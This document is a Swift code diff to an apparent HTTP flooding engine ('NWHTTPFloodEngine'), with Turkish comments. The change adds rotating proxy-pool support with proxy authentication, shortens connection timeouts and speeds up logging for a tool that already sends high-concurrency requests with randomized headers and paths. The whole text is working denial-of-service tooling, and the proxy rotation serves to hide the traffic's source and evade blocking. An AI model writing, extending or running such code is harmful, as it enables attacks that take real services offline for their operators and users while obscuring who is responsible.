@@ -17,6 +17,7 @@ struct NWFloodConfig {
     var timeout: TimeInterval
     var randomizeHeaders: Bool
     var randomizePath: Bool
+    var proxy: ProxyConfig? // YENİ: Proxy desteği
 }
 
 struct NWFloodStats: Equatable {
@@ -38,6 +39,7 @@ struct NWFloodLogEntry: Identifiable {
     let ms: Int
     let bytes: Int
     let error: String?
+    let proxy: String?
 }
 
 @MainActor
@@ -51,6 +53,8 @@ final class NWHTTPFloodEngine: ObservableObject {
     private var ticker: Task<Void, Never>?
     private var deadline = Date()
     private var config: NWFloodConfig?
+
+    private var proxyPool: ProxyPool? // YENİ
 
     private let stateLock = NSLock()
     private var sentC = 0
@@ -66,13 +70,15 @@ final class NWHTTPFloodEngine: ObservableObject {
     private var bgObserver: NSObjectProtocol?
     private var idlePrev = false
 
-    func start(config: NWFloodConfig) {
+    // YENİ: ProxyPool parametresi eklendi
+    func start(config: NWFloodConfig, pool: ProxyPool? = nil) {
         guard !running else { return }
         let safeMax = DeviceCapability.maxNWSockets
         var cfg = config
         cfg.concurrency = max(1, min(config.concurrency, safeMax))
 
         self.config = cfg
+        self.proxyPool = pool
         running = true
         startedAt = Date()
         stateLock.lock()
@@ -102,7 +108,7 @@ final class NWHTTPFloodEngine: ObservableObject {
 
         ticker = Task { [weak self] in
             while !Task.isCancelled {
-                try? await Task.sleep(nanoseconds: 500_000_000)
+                try? await Task.sleep(nanoseconds: 300_000_000) // Loglar daha hızlı aksın
                 guard let self else { break }
                 let alive = await self.running
                 if !alive { break }
@@ -154,24 +160,31 @@ final class NWHTTPFloodEngine: ObservableObject {
             stateLock.unlock()
             if stopped { return }
 
+            var currentProxy: ProxyConfig? = nil
+            if cfg.proxy != nil { // Eğer config'de proxy varsa
+                 currentProxy = proxyPool?.next()
+            }
+
             let t0 = Date()
             do {
-                let result = try await performOne(cfg: cfg)
+                let result = try await performOne(cfg: cfg, proxy: currentProxy)
                 let ms = Int(Date().timeIntervalSince(t0) * 1000)
                 record(success: true, bytes: result.bytes, status: result.status,
-                       ms: ms, path: result.path, method: cfg.method, error: nil)
+                       ms: ms, path: result.path, method: cfg.method, error: nil, proxy: currentProxy)
+                if let p = currentProxy { proxyPool?.reportSuccess(p, latencyMs: ms) }
             } catch {
                 let ms = Int(Date().timeIntervalSince(t0) * 1000)
                 record(success: false, bytes: 0, status: 0,
                        ms: ms, path: cfg.path, method: cfg.method,
-                       error: classify(error))
+                       error: classify(error), proxy: currentProxy)
+                if let p = currentProxy { proxyPool?.reportFailure(p, hard: true) }
             }
         }
     }
 
     private struct OneResult { let bytes: Int; let status: Int; let path: String }
 
-    private func performOne(cfg: NWFloodConfig) async throws -> OneResult {
+    private func performOne(cfg: NWFloodConfig, proxy: ProxyConfig?) async throws -> OneResult {
         var path = cfg.path
         if cfg.randomizePath {
             let sep = path.contains("?") ? "&" : "?"
@@ -190,22 +203,44 @@ final class NWHTTPFloodEngine: ObservableObject {
         headers["Host"] = cfg.hostHeader
         headers["Connection"] = "close"
 
-        var req = "\(cfg.method) \(path) HTTP/1.1\r\n"
+        // YENİ: Proxy varsa Absolute URI kullan (HTTP için)
+        var req = ""
+        if let proxy {
+            // HTTP Proxy destekli ise
+            if cfg.useTLS {
+                 throw NSError(domain: "NW", code: -5, userInfo: [NSLocalizedDescriptionKey: "https-proxy-unsupported"])
+            }
+            let scheme = "http"
+            req = "\(cfg.method) \(scheme)://\(cfg.hostHeader)\(path) HTTP/1.1\r\n"
+            if let u = proxy.username, let p = proxy.password {
+                let authStr = "\(u):\(p)"
+                let base64 = Data(authStr.utf8).base64EncodedString()
+                headers["Proxy-Authorization"] = "Basic \(base64)"
+            }
+        } else {
+            req = "\(cfg.method) \(path) HTTP/1.1\r\n"
+        }
+
         for (k, v) in headers { req += "\(k): \(v)\r\n" }
         if let body = cfg.body, cfg.method != "GET", cfg.method != "HEAD" {
             req += "Content-Length: \(body.count)\r\n\r\n"
             var data = req.data(using: .utf8) ?? Data()
             data.append(body)
-            return try await sendRaw(cfg: cfg, data: data, path: path)
+            return try await sendRaw(cfg: cfg, data: data, path: path, proxy: proxy)
         } else {
             req += "\r\n"
-            return try await sendRaw(cfg: cfg, data: req.data(using: .utf8) ?? Data(), path: path)
+            return try await sendRaw(cfg: cfg, data: req.data(using: .utf8) ?? Data(), path: path, proxy: proxy)
         }
     }
 
-    private func sendRaw(cfg: NWFloodConfig, data: Data, path: String) async throws -> OneResult {
+    private func sendRaw(cfg: NWFloodConfig, data: Data, path: String, proxy: ProxyConfig?) async throws -> OneResult {
         let params = NWParameters.tcp
-        if cfg.useTLS {
+        
+        // Proxy bağlantısında TLS kullanmıyoruz (CONNECT gerekir)
+        let connHost = proxy?.host ?? cfg.host
+        let connPort = proxy != nil ? UInt16(proxy!.port) : cfg.port
+
+        if proxy == nil && cfg.useTLS {
             let tls = NWProtocolTLS.Options()
             let sec = tls.securityProtocolOptions
             sec_protocol_options_set_tls_server_name(sec, cfg.host)
@@ -216,12 +251,12 @@ final class NWHTTPFloodEngine: ObservableObject {
         }
         if let tcpOpt = params.defaultProtocolStack.transportProtocol as? NWProtocolTCP.Options {
             tcpOpt.noDelay = true
-            tcpOpt.connectionTimeout = Int(max(2, min(cfg.timeout, 10))) // HATA DÜZELTİLDİ
+            tcpOpt.connectionTimeout = Int(max(2, min(cfg.timeout, 3))) // Timeout düşürüldü
         }
 
         let conn = NWConnection(
-            host: NWEndpoint.Host(cfg.host),
-            port: NWEndpoint.Port(integerLiteral: cfg.port),
+            host: NWEndpoint.Host(connHost),
+            port: NWEndpoint.Port(integerLiteral: connPort),
             using: params
         )
 
@@ -325,14 +360,14 @@ final class NWHTTPFloodEngine: ObservableObject {
     }
 
     private func record(success: Bool, bytes: Int, status: Int, ms: Int,
-                        path: String, method: String, error: String?) {
+                        path: String, method: String, error: String?, proxy: ProxyConfig?) {
         stateLock.lock()
         if !stopFlag {
             sentC += 1
             if success && (200...399).contains(status) { okC += 1 } else { failC += 1 }
             bytesC += bytes
             logBuf.append(NWFloodLogEntry(ts: Date(), method: method, path: path,
-                                          status: status, ms: ms, bytes: bytes, error: error))
+                                          status: status, ms: ms, bytes: bytes, error: error, proxy: proxy?.maskedDisplay))
             if logBuf.count > 300 { logBuf.removeFirst(logBuf.count - 300) }
         }
         stateLock.unlock()
